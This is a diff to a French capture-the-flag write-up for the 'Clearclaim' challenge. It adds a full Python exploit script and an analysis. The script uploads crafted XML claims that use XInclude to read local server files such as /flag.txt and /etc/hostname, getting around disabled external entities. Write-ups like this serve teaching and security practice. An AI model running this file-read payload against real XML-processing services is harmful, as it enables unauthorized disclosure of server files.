@@ -70,6 +70,62 @@ Ici, ça ne fonctionne pas : le parseur a les entités externes désactivées (b
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Clearclaim" (Hack The Holiday's 2026, HARD, 350 pts)
+-----------------------------------------------------------------------------
+Le portail valide des fichiers de reclamation au format XML. Le parseur a les
+ENTITES externes desactivees (les payloads XXE classiques <!ENTITY ... SYSTEM>
+sont bloques), MAIS il laisse actif le traitement **XInclude**. On lit donc le
+flag via <xi:include href="file:///flag.txt" parse="text"/> : le contenu du
+fichier est inline dans le document et renvoye dans le rapport de validation.
+
+Usage : python exploit.py https://<instance>.mystery-challenges...
+"""
+import sys, re, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+S = requests.Session()
+
+def validate(xml):
+    r = S.post(BASE + "/api/claims/validate",
+               files={"claim": ("claim.xml", xml.encode(), "text/xml")}, timeout=20)
+    return r.status_code, r.text
+
+# XInclude : fonctionne meme quand les entites externes (DOCTYPE/ENTITY) sont
+# desactivees, car c'est une fonctionnalite distincte du parseur.
+def xinclude(path):
+    return (
+        '<?xml version="1.0"?>\n'
+        '<claim xmlns:xi="http://www.w3.org/2001/XInclude">\n'
+        '  <provider>Maple Street Dental</provider>\n'
+        '  <subscriber><name>Carla Dominguez</name><memberId>MEM-1001</memberId></subscriber>\n'
+        '  <payer>Northwind Dental</payer>\n'
+        '  <services><service><code>D0120</code><fee>65.00</fee></service></services>\n'
+        '  <remarks><xi:include href="file://' + path + '" parse="text"/></remarks>\n'
+        '</claim>'
+    )
+
+def main():
+    # (facultatif) connexion a la demo practice si requise par le portail
+    S.get(BASE + "/portal", timeout=20)
+
+    for path in ["/flag.txt", "/app/flag.txt", "/flag", "/etc/hostname"]:
+        code, body = validate(xinclude(path))
+        flag = re.search(r"WEBVERSE\{[^}]+\}", body)
+        print(f"[*] file://{path:<16} -> {code}  {'FLAG!' if flag else body[:90].strip()[:90]}")
+        if flag:
+            print("\n[+] FLAG :", flag.group(0)); return
+    print("[-] flag non trouve a ces chemins (ajuster).")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analyse
 
 **Le chemin d'attaque de A à Z.** Le portail accepte un fichier XML de réclamation et en réaffiche certains champs dans son rapport de validation. Le parseur bloque les entités externes, ce qui neutralise le payload XXE classique, mais il laisse XInclude actif. On construit donc une réclamation qui inclut, via `<xi:include href="file:///flag.txt" parse="text"/>`, le contenu du fichier flag dans un champ réaffiché (`remarks`). Le serveur lit le fichier, l'insère dans le document, puis renvoie ce champ dans le rapport : le flag apparaît directement dans la réponse.
